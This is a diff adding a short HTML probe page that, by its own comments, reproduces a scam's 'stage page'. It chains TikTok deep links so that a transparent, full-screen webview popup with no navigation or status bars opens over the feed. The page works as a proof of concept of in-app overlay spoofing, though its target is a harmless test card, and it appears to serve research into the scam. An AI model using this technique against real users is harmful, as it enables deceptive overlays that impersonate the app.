@@ -1,0 +1,17 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>probe16</title></head>
+<body style="margin:0;background:#131;color:#9f9;font:13px monospace;padding:60px 12px 12px;word-break:break-all">
+<b>probe16: stage page v3 (mirrors the scam's stage step, harmless)</b><pre id="o"></pre>
+<script>
+// Same two moves as the scam's stage page: open an overlay, then return to the feed so it sits over the feed.
+// Overlay target: our harmless test card (TikTok-hosted playable, v2).
+var o = document.getElementById('o'); function log(m) { o.textContent += new Date().toISOString().slice(11, 19) + ' ' + m + '\n'; }
+var CARD = 'https://sf-tk-sg.ibytedtos.com/obj/union-fe-sg/playable/8283fcdaaf8101e07dca6587a67fe895/index.html';
+var H = '&use_spark=1&trans_status_bar=1&container_bg_color=00000000&loading_bg_color=00000000&hide_loading=1&hide_nav_bar=1&hide_more=1&should_full_screen=1&hide_status_bar=1&hide_title_bar=1&width=100%25&height=100%25&radius=0';
+var POP = 'snssdk1233://webview_popup?url=' + encodeURIComponent(CARD) + H;
+log('loaded ' + location.href);
+// v3: feed, then the overlay right behind it (both leave before TikTok tears this page down).
+setTimeout(function () {
+  log('back to feed'); location.href = 'snssdk1233://feed';
+  [100, 250, 500].forEach(function (t, i) { setTimeout(function () { log('open overlay #' + (i + 1)); location.href = POP; }, t); });
+}, 1000);
+</script></body></html>
